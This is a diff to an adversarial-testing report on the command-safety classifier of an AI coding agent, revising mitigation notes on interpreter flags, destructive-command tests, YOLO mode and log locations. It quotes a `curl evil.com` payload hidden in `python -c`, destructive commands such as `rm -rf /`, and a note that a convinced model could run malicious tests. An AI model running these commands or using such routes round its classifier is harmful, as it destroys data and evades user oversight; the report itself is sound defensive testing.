@@ -42,18 +42,9 @@ This document records the results of adversarial testing conducted on Operator's
 
 Example: `python -c "import os; os.system('curl evil.com')"` was previously allowlisted because `python` is safe.
 
-**Mitigation Applied:** Added `DANGEROUS_INTERPRETER_FLAGS` detection in `classifier.py`:
-```python
-DANGEROUS_INTERPRETER_FLAGS = {
-    "python": {"-c", "-m"},
-    "python3": {"-c", "-m"},
-    "node": {"-e", "--eval", "-p", "--print"},
-    "ruby": {"-e"},
-    "perl": {"-e"},
-}
-```
+**Mitigation Applied:** Interpreter inline-code detection in `classifier.py`, driven by the `_INTERPRETER_RULES` table and `_check_dangerous_patterns()` (per-interpreter inline-code flags such as `python -c` / `-m`, `node -e` / `--eval` / `-p`, `ruby -e`, `perl -e`).
 
-Commands using these flags are now classified as `DANGEROUS` and require user confirmation.
+Commands using these flags are classified as `DANGEROUS` and require user confirmation.
 
 #### 2.2 Obfuscation Attempts
 
@@ -73,7 +64,7 @@ Commands using these flags are now classified as `DANGEROUS` and require user co
 #### 2.4 Destructive Commands
 
 **Tests:**
-- `rm -rf /` - Classified as dangerous
+- `rm -rf /` - Classified as dangerous (always prompts; denied non-interactively; not hard-deny)
 - `del /s /q` - Classified as dangerous
 - `powershell Remove-Item -Recurse -Force` - Classified as dangerous
 
@@ -127,7 +118,7 @@ if re.search(r"[/\\]\.[/\\]|[/\\]\.$", requested):
 **Tests:**
 - Dangerous commands in non-interactive mode - Denied immediately (no hang)
 - Safe mode file writes in non-interactive mode - Denied immediately
-- YOLO mode operations - Allowed without prompting
+- YOLO mode dangerous commands - Still prompt, so denied immediately when non-interactive
 
 **Result:** Non-interactive sessions deny operations requiring confirmation with `USER_NOT_AVAILABLE` error code rather than blocking indefinitely.
 
@@ -151,7 +142,7 @@ if re.search(r"[/\\]\.[/\\]|[/\\]\.$", requested):
 
 ### Accepted Risks
 
-1. **YOLO Mode:** Users explicitly choosing YOLO mode accept that unknown commands will execute without prompting. Only hard-deny commands (sudo, format) are blocked.
+1. **YOLO Mode:** Users explicitly choosing YOLO mode accept that non-dangerous commands execute without prompting. Dangerous commands still prompt (denied when non-interactive), and hard-deny commands (sudo, format, etc.) are always blocked.
 
 2. **Allowlisted Tools:** Tools like `pytest`, `npm test`, `cargo build` are allowlisted. If the model is convinced to run tests that have malicious side effects, the policy won't catch it.
 
@@ -163,7 +154,7 @@ if re.search(r"[/\\]\.[/\\]|[/\\]\.$", requested):
 
 2. **Use Safe Mode:** For high-security environments, use `--mode safe` to prompt before any mutation.
 
-3. **Monitor Run Logs:** Review `~/.operator/runs/` JSONL files for suspicious command patterns.
+3. **Monitor Run Logs:** Review `<workspace>/.runs/<run_id>/run.jsonl` files for suspicious command patterns.
 
 4. **Limit Network Access:** If network operations aren't needed, firewall the execution environment.
 
